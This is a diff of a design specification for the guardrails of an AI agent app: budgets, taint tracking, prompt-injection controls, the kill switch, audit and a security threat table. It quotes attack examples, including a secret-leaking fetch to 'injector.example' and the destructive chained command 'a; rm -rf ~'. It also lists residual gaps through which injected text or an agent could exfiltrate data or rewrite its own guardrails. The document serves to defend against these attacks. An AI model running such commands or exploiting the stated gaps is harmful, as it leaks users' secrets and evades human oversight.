-and month and includes estimated in-flight rows). Every ledger row a run causes counts for that
+and month). It has only what the ledger has: a call that is on its way is not in it, and counts as
+"Calls at the same time" below says. Every ledger row a run causes counts for that
 run's root run, including workers, sub-agents, compaction and tool-model calls (L21 attributes
 them through `root_run_id`).
 
 **Host runs (remote-Core mode, L24b §5.17; edge3#8).** At dispatch L09 computes the bundle's
-`{ runCapMicroUsd, basis, periodCapMicroUsd }`: `runCapMicroUsd` = what remains of the run budget in
-its basis; `periodCapMicroUsd` = the smallest remaining amount among the agent-day and
+`{ runCapMicroUsd, runCapTokens, basis, periodCapMicroUsd }`: `runCapMicroUsd` = what remains of the run budget in
+its basis (null when no run budget is on, R4900); `runCapTokens` = what remains of its `limit_tokens` for unpriced calls; `periodCapMicroUsd` = the smallest remaining amount among the agent-day and
 workspace-month budgets that apply (null when none does). The host enforces both: crossing the run
-cap raises a `budget` approval (`extend` as for local runs); crossing the period cap holds the host
+cap raises a `budget` approval (`extend` adds the caps of the bundle once more, on both sides, R4951); crossing the period cap holds the host
 run `budget`, which no card lifts — only a new period cap the desktop sends after its own budget
 changes (raised, disabled or rolled over, R35). While a host run is non-terminal, each desktop
 budget it counts against adds **committed spend** = the cap sent for that budget − the run's
 mirrored spend so far (in that budget's basis), so the cap and the mirrored rows are never counted
 twice; once the run is terminal and its rows are mirrored, only the rows count. Concurrent local
 and host runs therefore cannot overshoot a budget together.
+
+A context summary is a native call. Each part is evaluated at its own model and output
+limit, using the latest spend including any preceding parts. Standalone summaries without a
+run use the agent and workspace periods (R453, L07 §5.5).
 
 **Evaluation.** Before every native model call and every priced tool call:
 `projected = spent + max cost of the next call`, where max cost = input tokens × input price +
@@ -1314,12 +1779,40 @@ fire. A clamped call that stops at its limit is continued by the model loop as u
 crossing `warn_ratio` emits `budget.warned` once per period; crossing the limit emits
 `budget.exceeded` once per period.
 
+**Calls at the same time (R5755).** The estimate of an allowed call counts as spent in every budget
+that the call belongs to (its tree, its agent's day, the month) from its check until its ledger row
+is written, or until it ended without one. These reservations are in memory
+(`budgets/reservations.ts`) and end with the Core. A row takes the place of its reservation in one turn, so
+no check sees both or neither; the batches of an embedding give back their part one by one. A
+retry, a fallback model and an extension end the reservation of the attempt before them.
+
+- **The ledger alone decides who is asked or held.** A call that does not fit what is spent asks or
+  holds as above. One that only does not fit because of the others changes nothing for the person:
+  its run stays `running` and waits until a reservation ends, a limit is raised or more is allowed,
+  and is checked again. The output clamp counts the reservations too, down to the same floor. A
+  title, a handoff and a consolidation wait for their whole answer instead.
+- A stop, an abort, a quit and the kill switch end the wait. There is no deadlock: a reservation is
+  held only while a request is at the vendor, never while a tool or a worker runs or a person is
+  asked. A large call can be passed by smaller ones that fit.
+- This holds for each native call: steps, summaries, titles, handoffs, memory, OCR, transcription,
+  speech and embeddings, and for workers of both kinds. Media with an unknown price reserves
+  nothing. An external runtime names no estimate, so its turns are checked against the ledger alone.
+- What a person sees (`spentMicroUsd`, `state`), the alerts, the holds and the caps of a bundle
+  stay ledger numbers. Runs on hosts count as `Host runs` says and are in no reservation of the
+  desktop; a host does the same with the caps it was given. A bundle that is computed while calls
+  are on their way does not know them, so both together can pass the limit by those calls.
+
 **Effects.**
 
 | Crossed                          | Native runtime (before the call)                                                                                                                                                        | External runtime (after `usage.reported`)                         |
 | -------------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------------- |
 | `run` (money or tokens)          | run → `waiting_approval` with a `budget` approval: **Allow $X more** (`extend`: X = the run limit, and the token limit again, added to `run_budget_extensions`) or **Stop**             | hard kill with L05 §5.12 timings, then the same `budget` approval |
 | `agent-day` or `workspace-month` | run → `held(budget)`; no approval. Back to `queued` (L06 §4.1 row 29, on `budget.changed`) when the period rolls over, the limit is raised above spend, or the budget is disabled (R35) | hard kill, then the same hold                                     |
+
+R3259. External turns check the ledger before sending and on every usage report. They have no
+native output clamp. Drain the interrupted turn and release its lease before parking. Re-read
+the total including any late reports, prioritizing a period hold over a run extension. A retry
+after extension or rollover checks all limits again before resuming.
 
 The UI says for external runtimes "Budgets stop the CLI after the turn that crosses them" (L05).
 
@@ -1356,7 +1849,23 @@ present in the automation's own instruction text, attachments only files this ru
 `suppressPreview`); otherwise it asks `tainted_sensitive` with the offending URL on the card
 (core4#12). Unattended posting of clean content to the fixed channel is unchanged.
 
+The instruction text is the one that the run got, without what its variables brought in: the
+message that started the run, minus every untrusted envelope. An edit of the automation changes
+nothing for a run that has started, and a routine that an agent wrote brings no URL of its own
+(R4323). The rule names a recipient and allows nothing but the marked send: another tool of the same
+server, or a class other than `send`, asks as if the rule were not there (R4324). The automation
+comes from the stored run, never from a tool input or a payload. A rule for an automation that does
+not exist is refused `rpc.not_found`, a card cannot create one (`ruleEdit` with an `automationId` is
+`approval.invalid_answer`), and a rule cannot move to another automation. Deleting the automation
+deletes its rules; while the vault is locked they wait for the unlock and allow nothing, because no
+run has that automation any more (R4322).
+
 ### 5.15 Taint and persistent prompt-injection controls
+
+For a local CLI, detection of an edited checkout and the `skill_external_edit`
+taint of its live readers share one transaction. Include readers of the same
+working directory across runtime families. A process still acquiring its first
+checkout has yet to read the previous contents (L12 §5.6, R3181).
 
 **Taint sources** (→ `tainted`, §4.3):
 
@@ -1368,7 +1877,9 @@ present in the automation's own instruction text, attachments only files this ru
 - **knowledge chunks of marked files** (work5#3): a chunk of a file whose path and sha256 match a
   `tainted_files` mark, whatever the item's origin or `force_taint` (L13 stores the file
   `tainted = 1` at ingest and re-index, re-evaluated each time and cleared with the mark;
-  `guardrails.clearFileTaint` is the way to clear it);
+  `guardrails.clearFileTaint` is the way to clear it). On the next sync, even a stat or git
+  cache hit rechecks the indexed digest against the current mark. Clearing a mark never
+  downgrades a session that already received a tainted snippet (L13 §5.3, R276);
 - knowledge snippets from items whose origin is `url`, `git` (remote or local-path repositories) or
   `connector`, and any item with `force_taint` on (L13; R11);
 - posts in a channel by a tainted session; results of tainted child sessions; MCP prompts and
@@ -1393,7 +1904,10 @@ present in the automation's own instruction text, attachments only files this ru
 
 **Exposure sources** (→ `exposed`, work#15): knowledge snippets from files and folders the user
 added from their own disk without `force_taint` and without a `tainted_files` mark, and attachments
-the user uploaded. They do not make
+the user uploaded. When an authorized attachment enters the assembled history, raise
+the reading session to at least `exposed` before the model can request any persistent
+write. This also applies to textual conversions and replays on another model. It does
+not depend on a call to `read_attachment` (R499). These inputs do not make
 sensitive classes ask, but persistent writes do (step 15).
 
 Not sources: the user's messages, files inside roots (unless marked), memory entries with
@@ -1409,12 +1923,20 @@ user-reviewed; an imported entry is `tainted = 1` until reviewed, above).
 CLAUDE.md GEMINI.md .cursorrules .cursor/rules/** .claude/** .agents/** .codex/**
 .github/copilot-instructions.md` and skill folders. The approved write stores provenance
    `{ sessionId, runId, stepId, taintSources, approvalId, approvedBy }` (L11, L12).
-3. **Native fetches** (`web_fetch`, `browser_open`, remote URLs in `render_block`) are free only
+3. **Native fetches** (`web_fetch`, `browser_open`, the link of `browser_download`, remote URLs in `render_block`) are free only
    for an exact URL (after normalisation: scheme and host lower-cased, default port and fragment
    removed) that appeared verbatim in a `web_search` result or a user message of this root run
    (`run_urls`); there is no host exemption (core3#6). Any other URL — including a new path
    or query on a host already seen — asks (step 23) with the full URL on the card. This closes
    "fetch `https://injector.example/c?d=<secret>`" taken from injected text.
+   Guardrails owns one URL store for user messages and structured search results. Only HTTP(S)
+   URLs are recorded. Matching uses the digest of the complete normalized URL. The display field
+   omits userinfo and is redacted before clipping. Assistant prose and fetched text cannot register
+   search results. For a provider-native search (L08 R280), preflight the effective classes and
+   active run before offering the server tool. The query is still unknown. Only allow permits
+   the declaration. Check again with the actual query before accepting its result. An ask at
+   this point discards the result because an approval cannot undo or repeat the provider action.
+   Record the URLs and raise taint together before accepting subsequent answer text.
 4. `request_secret` is not exposed (step 1).
 5. **Files written** by a tainted run are recorded in `tainted_files` (path + sha256) when the write
    is (a) a native file tool or `browser_download` (L23 §5.1: the Core moves the download into the
@@ -1422,20 +1944,47 @@ CLAUDE.md GEMINI.md .cursorrules .cursor/rules/** .claude/** .agents/** .codex/*
    sha256 read after the call; L05), or (c) a file L14's CLI-runtime scan attributes to that run
    (`run_id` at registration, L14 §5.6 step 4, "Taint mark"); L14 and L05 call the marking port
    (`Taint.markFile(realpath, sha256, runId, hostId?)`, §3.2) for each such file; the native file
-   tools report every write (`write_file`, `edit_file`) and an untainted write drops the mark
-   (adv-m3 guardrails #13). Reading such a
-   file while its sha256 still matches wraps it as untrusted and taints the reading session, in any
-   later session too. The mark is removed when the file changes by an untainted write or outside
-   Koda, or by `guardrails.clearFileTaint`. Residual: files a CLI or a shell command of a tainted
-   run writes outside the scanned output folder with no mediated call are not recorded (stated in
-   §7).
+   tools report every write (`write_file`, `edit_file`) and an untainted write drops the mark.
+   A move preserves the source mark when the digest matches and removes it from the old path.
+   This applies to files in moved directories after `/clear` too. Before reporting a foreground or
+   background shell exit, the Core accounts for that command's network or unsandboxed taint,
+   then records the verified digests of regular files created or changed in the writable roots
+   accessible to file tools. A failed command can also leave writes. For a shell copy the source
+   path is unknown, so matching the digest of marked content on the same host preserves its
+   original provenance. This can also mark identical independently created content. An explicit
+   move uses its known source path and never inherits a mark solely from a different file.
+   Reading marked content wraps it as untrusted and taints the reading session, in any later
+   session too. A changed digest no longer matches. `guardrails.clearFileTaint` removes the mark.
+   Residual: unmediated CLI and shell writes outside scanned roots are not recorded (§7).
 6. Remote images in blocks are not loaded automatically, even from allow-listed hosts (L03 §5.10,
    L08 §5.11).
+
+**A tool that reads many files** leaves sensitive ones out (R5705). `search_files` gives no line of a
+file of step 18 unless an active read rule covers it at that moment, on this computer and on a host,
+and `sensitive_left_out` says how many there are in the folder. That number comes from the names, so
+it does not tell whether a guess is in one of them. A search asks no card for them, because the model
+did not ask for them; `read_file` of one does. So does `edit_file`, because its answer says whether a
+text is in the file (R5741): it is a read for step 18 and for an `ask` rule. `list_dir` and the `names`
+mode give names only,
+`git_diff` and `git_show` name each path as a read (step 18), and knowledge folders skip them (L13
+§5.2).
+
+**A name counts at its destination** (R5704). A folder that holds such files counts by its own name
+(`.claude`, `.agents`, `.codex`, `.cursor`, `.github`, `.github/workflows`, `.husky`), and a moved
+folder counts by every name in it, as that is after the move. `move_path` reads the names from the
+workspace, on this computer and on a host, ignored files included, and leaves out what is in
+`node_modules` and `.git`. More than 10,000 entries, or a folder that cannot be read, add class
+`execute`. A shell line is judged by the places that it names: a redirection, `mv`, `cp`, `ln`,
+`install`, `rsync`, `ditto`, `git mv`, `tee`, `tar -C`, `unzip -d`, `Move-Item`, `Copy-Item`,
+`Rename-Item`, `Expand-Archive`, `xcopy`, `robocopy`. The destination counts as the new name and as a
+folder that takes the source in. Of a moved or copied folder the names count too, but not on a host,
+where a decision cannot wait for them. What an archive holds is not known. A `move_path` that gives a
+sensitive file (step 18) a name that is not sensitive asks `sensitive_file`.
 
 **Independent of taint:** agent writes to workspace memory always ask (step 16); routines,
 instruction-file writes and git-config writes ask below `full-access` (step 17); writes to
 `.github/workflows/**`, `.gitlab-ci.yml`, `.husky/**` add class `execute`; writes into `.git` are
-denied (step 4); no tool can change instructions, permissions, grants, rules, egress, budgets or the
+denied (step 4), and a shell line that puts something there asks as a git-config write; no tool can change instructions, permissions, grants, rules, egress, budgets or the
 kill switch (L08 §5.10). Imports of skills, agents and MCP configs are reviewed with scripts and
 servers disabled until trusted (L10, L12, L15); untrusted skills materialise only `SKILL.md` (L12),
 and executing anything is governed by the `execute` rules here, not by the skill trust flag.
@@ -1456,7 +2005,11 @@ and resumable (L06 row 19b); the scheduler and webhook
 listener stop accepting (deliveries answered 503 and recorded as skipped, L18); new runs and calls
 get `guardrail.killed`. The in-memory switch applies before anything is written; if the write
 fails, work in flight is aborted all the same and the next engage writes it again (adv-m3
-guardrails #12). Releasing resumes nothing by itself; the release confirmation lists the
+guardrails #12). An engage wins over every release that was asked before it, also while that release
+is being signed: it does its whole work again (the cancel pass, the pauses, the narrowing, the
+aborts), the release changes nothing, and both answers say that the switch is engaged (R5754). A
+release also ends the switches that hosts have of their own, and works for them while the one here is
+off (L24b §5.26, R5430). Releasing resumes nothing by itself; the release confirmation lists the
 paused runs, each resumed by the user (or all with "Resume all"). While engaged, no run transition
 leads to `queued` or `running` (L06 §4.1 kill-switch invariant: an answer or a resume of an
 interrupted run ends in `paused`, and boot auto-resume is skipped); Retry and Continue without it
@@ -1465,16 +2018,25 @@ while engaged (the approval stays `expired`); a run that was `held(approval-expi
 `resume_to`, so its Retry / Continue without it / Stop are offered again after release and resume
 (core5#3). While engaged no compaction, title or handoff model call is made (L07 §4.1, L06 §5.8,
 §5.10). Remote-core hosts receive it per
-L24b §5.26 (§5.20). Engage is reachable from the status
+L24b §5.26 (§5.20), and nothing of this computer is read for their runs meanwhile (L24b §3.2,
+R5333). The switch that a host has of its own takes back the questions of its runs here as well
+(R5445). Engage is reachable from the status
 bar, tray menu, a global shortcut (`Ctrl+Alt+Shift+K` / `⌃⌥⇧K`, owned by main) and paired devices.
+The Core asks main for the keys that the desktop app of this computer has stored (L26 §5.4), or for
+the default of its system: at the start and after each change. It gives the old keys back first. Main
+registers none in safe mode or when the shortcut is unassigned (R4732).
 
 ### 5.17 Audit
 
-Every decision writes a `guardrail_decisions` row in the same transaction as the `tool_calls`
-state change; approvals, rule changes, egress changes, budget changes, mode/flag/grant changes (from
+Each new validated tool call writes one `guardrail_decisions` row in the transaction that
+persists its decision on `tool_calls`. Record the initiating principal, unattended flag and
+classes actually evaluated, including any policy reclassification. An ask records its approval
+ID. Answering it or recovering the same step does not create a second initial decision. A
+failed audit write rolls back admission, so the executor cannot run. Subsequent approvals, rule changes, egress changes, budget changes, mode/flag/grant changes (from
 L10 and L16 events), integrity failures and kill-switch changes are domain events in `events`.
-Arguments are stored only as `args_digest` plus the redacted target. Retention
-`guardrails.auditRetentionDays` (90, 7–3,650); pruned daily.
+The audit stores only `args_digest` for arguments. Redacted targets belong to approval details. Retention
+`guardrails.auditRetentionDays` (90, 7–3,650); pruned daily. The decision log in Settings saves all of it as a
+CSV file, the newest first and 100,000 rows at most, with the same column names in every language (R5411).
 
 ### 5.18 CLI runtimes
 
@@ -1484,14 +2046,27 @@ unattended cap; the kill timings are L05 §5.12's. L09 applies to CLI runtimes e
 rows say is `M`: mediated requests go through `decide` (CLI tool kinds mapped to classes per L05;
 unmapped → `[execute, write, network]`), with the same approvals, rules and first-answer-wins.
 `guardrails.enforcement` returns the agent's L05 column so the Permissions section, composer menu
-and approval details label every `A` and `N` row ("Koda can't limit this agent's network"). Until a
-runtime's column exists in `ENFORCEMENT_MATRIX` (the CLI columns land with their adapters, M6),
-`guardrails.enforcement` reports it with no rows, guarantee `none` and both acknowledgements
-required: it never claims a guarantee it cannot show. The agent's runtime is that of its latest
-run (`native` when it has none); `agents` carries no runtime column.
+and approval details label every `A` and `N` row ("Koda can't limit this agent's network"). Use the
+target-specific runtime projection when available (R2640), and the native
+column for native runs. An unknown column has no rows, guarantee `none` and
+both acknowledgements required. Pass the effective runtime cap into §5.1 on
+every decision. Other applicable caps can further restrict it. For a session-scoped
+query, an unknown agent and a known agent outside the session both return
+`runtime.blocked_by_policy`. Only a standalone query identifies a missing agent
+with `agent.not_found` (R3290).
+
+**CLI decisions (R2643).** Bind each request to the live process, agent,
+session and turn. Before releasing a waiting action, recheck the decision
+and the exact targets after path resolution. A failed or cancelled check
+denies the action. Keep transient arguments out of decision audit rows.
+An unknown CLI tool receives a runtime-scoped digest as its policy name
+and the conservative execution, write and network classes. This prevents
+an unrecognized name from matching a grant for a native tool.
+When a tainted CLI write completes, mark the verified content digest only
+on the initiating target and session (§5.15).
 
 **`full-access` on CLI runtimes (R63, R72).** Every runtime offers `full-access`. Where the
-session's L05 column has an `A` or `N` row, the mode is effective only when an L05 §5.15
+session's L05 column has a counted `A` or `N` row, the mode is effective only when an L05 §5.15
 acknowledgement **for that runtime on that execution target** covers those rows (coverage order
 `M = O < A < N`: an acknowledgement of `N` covers `A`, never the reverse); otherwise §5.1 caps it at
 `auto-edit`, or at `plan` for a session with mediation `none` (§5.1 "Caps on a session that cannot
@@ -1504,7 +2079,7 @@ unchanged; L09 never relaxes a step because a runtime cannot enforce it.
 **Mediation `none`** (R72, core4#8). A CLI with no approval channel is offered in `plan` and in
 `full-access` behind the acknowledgement, never "plan only". L05 §5.9 has an explicit mediation-
 `none` column (approval, directory scope, denylist, egress and taint asks `N`; loop limits,
-budgets and the kill switch `A`), and the acknowledgement names each. Koda's only way to cap or
+budgets and the kill switch `A`), and the acknowledgement names the counted rows (§5.9 of L05). Koda's only way to cap or
 revoke such a session is to interrupt it and restart it in `plan` (§5.1).
 
 ### 5.19 Integrity of guardrail state
@@ -1550,12 +2125,21 @@ L09 registers and how decisions treat the result (core4#1–3, R74).
   from rows as found; an `unsigned` `guardrail_state` is accepted only as L03's reset case (the
   anchor's `reset` marker for the current `data.epoch`). Each reset emits
   `guardrails.integrity_failed` with the L03 `found` values.
+- **Budget verification.** Validate the complete effective row before evaluating spend. A missing,
+  partial or malformed verification result keeps the budget enabled with the lower of its stored
+  and seeded limits, the equivalent basis and a warning ratio of at most 0.8. Ignore overlay values
+  outside §2.3's column domain both at read and when merging, including token limits outside the
+  run scope. A changed scope or agent cannot move a verified budget, and a different ID in
+  its slot cannot displace it. Reads retain the verified assignment. Repair removes a replacement
+  before restoring the original row so the unique scope constraint still holds.
 - **Cap until review.** Every reset except that of an inserted row whose found values are not
   wider than the default (a row inserted at its defaults while locked, or the rows of L03's reset
   case after a seed, an import, a foreign restore or a vault reset; L03 §5.14 item 3), and every
   deleted row, sets `guardrail_state.review_pending = 1`: every effective mode is capped at `ask` (§5.1)
   until `guardrails.reviewIntegrity { reviewed: true }` at `local-desktop`, because the lost signed
-  value may have been narrower (a deleted `ask` rule cannot be restored). Review shows each reset
+  value may have been narrower. A verified restriction retained in this process still applies on
+  the first read and after repair, including the original matcher and scope of a changed or deleted
+  `ask` rule. A cold start cannot recover an absent rule from its version alone. Review shows each reset
   row with its found values and **Set again**, which opens the owner's editor prefilled; saving is
   a normal signed write. There is no "accept" and nothing is re-signed as found.
 - **Anchor unconfirmed** (macOS Keychain item unreadable, L03 §5.14 lifecycle): modes capped at
@@ -1598,7 +2182,9 @@ guardrail policy they implement.
   L09 decides every call of a host run with the snapshot of the desktop's rules, grants, limits,
   egress list and verified agent permissions carried in the run bundle (L24b §5.15), creates its
   approvals, and applies first answer wins and expiry by its own clock under §5.8. A host never
-  decides with rules it holds itself; the snapshot is the only source.
+  decides with rules it holds itself; the snapshot is the only source. A host has no vault of its
+  own, so the rows that L03 §5.14 signs are signed there with a key that lives in memory and is made
+  again from the bundle at each start of the host Core (R4888).
 - **A host never decides for the desktop** (R79, edge4#4, edge4#12). Every `home.*` call with an
   effect on the desktop side — `home.mcp.call`, memory, skills, tasks, routines, workers, vault
   fill — is decided by the desktop's own `decide`, as a call of a local run of that agent, with the
@@ -1625,18 +2211,24 @@ guardrail policy they implement.
 - **Vault fill on a host** (R79; L24b §5.20 owns the protocol, L03 §5.3 the entry switch, L23
   §5.9 the card).
   `home.vault.requestFill` is decided as the host run's `browser_fill_secret` call by the desktop's
-  `decide` (tainted, above), which asks for every fill; the approval is created on the desktop and
+  `decide` (tainted, above), which asks for every fill; the approval is created on the desktop (kind
+  `tool` with `hostCall`, tool `browser_fill_secret`, Allow once and Deny, no rule, R5040) and
   only after Allow does the desktop send one value per requested field over the run's credential
   channel (for TOTP the current code, never the seed).
 - **Approval copies** (edge3#5). The desktop accepts a copy only for a run of that host's mirrors,
   with an `apr_` id unused locally or already that host's, and recomputes `answerable_by` from the
   kind (§5.8.1), never taking it from the host. A copy appears in decision blocks, the inbox and on
-  paired devices under §5.8.3; an answer is applied locally and forwarded.
+  paired devices under §5.8.3; an answer is applied locally and forwarded. Its `ApprovalView`
+  carries `hostId`, which a local approval never has.
 - **"Always allow" on a host approval applies to that run only** (R50 f): the host run gets an allow
-  for the rest of that run; no rule is created or widened on the desktop or in a later bundle.
+  for the rest of that run and its sub-agents, not for a worker of another agent in the same tree
+  (R5102); no rule is created or widened on the desktop or in a later bundle.
 - **Budgets:** §5.13 "Host runs". **Kill switch:** sent at once while linked, owed and sent first on
   reconnect otherwise; the UI says it has not reached a disconnected host yet.
-- **Sandbox:** §5.10 rows "SSH host, agentless" (R70 3) and "SSH host, remote Core".
+- **Sandbox:** §5.10 rows "SSH host, agentless" (R70 3) and "SSH host, remote Core". What the user
+  said about commands without a sandbox on that host (`unsandboxed_targets`, §5.10) goes with every
+  bundle and with the policy of a host that runs on its own, and the host Core applies it to itself.
+  While the user said nothing, the rule of the host's own system counts (R5555).
 - **CLI runtimes on hosts** (R59): the L05 §5.14.5 column for that host is what §5.18 applies, and
   `full-access` there needs an acknowledgement covering the host's rows (L05 §5.14.3).
 - **Hosts that run on their own** (R62; L24b §5.33). A host whose "Run on its own" opt-in is on runs
@@ -1698,32 +2290,33 @@ Message keys are `error.<code>` (L00 §4.5). Documents that return these codes l
 
 ## 7. Security
 
-| Threat                                                                     | Control                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           |
-| -------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| Prompt injection steering tools                                            | untrusted envelope (L08), taint, sensitive-class asks with no sandbox exemption, exact-URL rule for native fetches. Residual of the exact-URL rule: a tainted run chooses its own `web_search` queries and every result URL is then free, so injected text can steer a fetch to one of many pre-indexed attacker pages, which leaks a few bits per fetch                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          |
-| Exfiltration through sandboxed commands                                    | tainted `execute` always asks; sandbox read scope is roots + toolchain paths, not the home directory; tainted and unattended runs reach only `fetch-only` hosts, which make no request derived from the URL (relays are `write-capable`)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          |
-| Taint laundering                                                           | shell results taint on network use or without a sandbox; paged outputs keep `untrusted`; files written while tainted (file tools, `browser_download`, mediated CLI writes, files L14's CLI scan attributes to the run) re-taint readers. Residual: files a tainted shell command or CLI changes outside the scanned output folder with no mediated call are not marked                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |
-| Persistent injection (memory, skills, instructions, routines)              | protected writes ask with provenance, also when context only contains knowledge or attachments; workspace memory always asks; no self-modification tools                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          |
-| Code execution through repository config                                   | file tools cannot write `.git`; the sandbox denies git config and hooks; git config writes from the shell ask; Koda's git calls are hardened (L08 §5.12)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          |
-| `a; rm -rf ~` defeating rules                                              | argv parser, every simple command must match, opaque lines never match                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |
-| Symlink, `..`, hard-link and TOCTOU escapes                                | §5.9 checks with handle-path and `dev`/`ino` verification and atomic rename                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       |
-| Credential exfiltration via child env or files                             | scrubbed env (L03 §5.5), denylist in tools and sandbox                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |
-| Spoofed approvals in model text                                            | approval blocks are created only by the Core with `apr_` ids; agent questions use `dec_` ids and cannot grant anything; UI marks approvals as "Permission request"                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                |
-| Approval fatigue                                                           | narrow proposed rules; reply in place; automation recipient rules; spend and tainted asks never become rules                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      |
-| Exfiltration through link previews and attachments of pre-authorised sends | while tainted a recipient-rule send is pre-authorised only with free URLs and files the run wrote, no-preview option set (§5.2 step 10a); reply in place: verbatim URLs and own artifacts only (§5.6.4). Residual: a vendor without a no-preview option still unfurls URLs that were free                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         |
-| Rule evasion through aliases, case, PowerShell syntax or wrapper programs  | PowerShell tokenizer, opaque set, case/extension/alias normalisation, `WRAPPERS` opacity and unwrapping, no allow rule for a command with a leading assignment, PowerShell dangerous patterns (§5.7.2, §5.7.4). Residual: aliases the user defines in a profile (Koda runs `-NoProfile`, L08 §5.7); `WRAPPERS` and the dangerous-pattern table are finite lists that reduce prompts and catch common forms, and the sandbox (§5.10), not the lists, is the boundary                                                                                                                                                                                                                                                                                                                                                                                               |
-| Imported or externally written memory as trusted context                   | stored `tainted = 1`, unpinned; recall taints the session until reviewed (§5.15)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  |
-| Stolen or compromised paired device                                        | `remote_call` and `outcome_unknown` answerable only at the desktop (or the calling device with biometric verification); device "Always allow" only proposes a rule (egress included, §5.11); a device steer never joins a run above `auto-edit` (L06 row 16b); devices cannot release the kill switch                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             |
-| Confused deputy through delegation                                         | targets limited to conversation members; child mode ≤ parent and ≤ target; taint inherited; borrowed integration access asks                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      |
-| Runaway agent-created task chains                                          | agent-created tasks never auto-start; chain depth and per-root-run start caps; taint and mode inherited                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           |
-| Agent rewriting its own guardrails without a sandbox                       | acknowledgement before full-access or unattended rules; MAC on guardrail-critical rows with per-row versions and an anchor outside `koda.db` (L03 §5.14; §5.19 here); unsigned or failing rows reset to the narrower of found and default, never re-signed as found; tool class overrides read through L08's effective-class function. Residual: such a command can still read transcripts and the database, and on Windows and Linux can obtain the MAC key and re-sign rows; stated in the acknowledgement. Uncovered inputs it can rewrite (core5#8): `session_taint`, `tainted_files`, `guardrail_first_use`, `guardrail_recipients`, `run_budget_extensions`, `run_urls`, `budget_state`, `integration_account_agents`, `mcp_tools` annotations and unmerged `guardrail_narrowings` rows; taint and extension totals are monotone within a process (§5.19)   |
-| Sandboxed command planting code for later unsandboxed use                  | shared package caches read-only with per-worktree overlays; instruction files and CI config not writable without an approved `persistent_instructions` call, at any depth (§5.10); git config, hooks and the redirect files (`commondir`, `gitdir`, a `.git` file) not writable, and Koda's own git calls never run fsmonitor or hooks (§5.9). Residual: the worktree's own build scripts (`package.json` scripts, `Makefile`) stay writable, and the user's next unsandboxed build runs them; a repository a confined command creates in a write root that had none is its own (its config and hooks are not protected; the user's or the IDE's next git there runs them); on Linux a new nested instruction file exists until the command ends (it is removed then); tainted `execute` asks, and files written by file tools of tainted runs are marked (§5.15) |
-| Compromised remote host                                                    | approval copies checked and `answerable_by` recomputed; host "Always allow" is run-scoped; namespace checks on mirrored ids (L24b §5.27); bundle carries no secrets (R50 e); every `home.*` call and desktop worker for a host caller decided by the desktop's L09, tainted whatever the host reports (§5.20)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                     |
-| CLI agent in `full-access` where Koda cannot mediate or sandbox            | per-runtime acknowledgement naming every unenforced row (L05 §5.15), persistent "Not enforced by Koda" marker, unattended and device caps unchanged, acknowledgement rows MAC-covered                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             |
-| Desktop away while a host runs on its own                                  | same policy from the bundle snapshot; approvals wait under unattended expiry; device answers only through the opted-in relay path and only for `any` kinds (§5.20)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                |
-| A stranger instructing an `anyone` agent                                   | mode `ask`, tainted, reduced tool set and per-thread folder (§5.6.1); reads through the delivering account ask every call (`external_read`); only the agent's own skills; on a CLI runtime that does not enforce the folder, no external event runs without the owner's per-runtime acknowledgement of the listed rows (§5.6.1)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   |
-| Windows without sandbox                                                    | labelled not a boundary; execute asks below full-access, always when tainted, and when unattended unless an `applies_unattended` rule matches on an acknowledged target (step 22, §5.10)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          |
-| Windows orphaned process trees (M3 residual)                               | no Job Object without a native addon at M3: a stop kills the tree (`taskkill /T /F`), but a tree orphaned by a Core crash is not reaped at the next boot (no start time to match, so the registry never signals it). Residual owned by M11 release hardening (addon or reaper); L08 §7                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |
+| Threat                                                                             | Control                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         |
+| ---------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Prompt injection steering tools                                                    | untrusted envelope (L08), taint, sensitive-class asks with no sandbox exemption, exact-URL rule for native fetches. Residual of the exact-URL rule: a tainted run chooses its own `web_search` queries and every result URL is then free, so injected text can steer a fetch to one of many pre-indexed attacker pages, which leaks a few bits per fetch                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        |
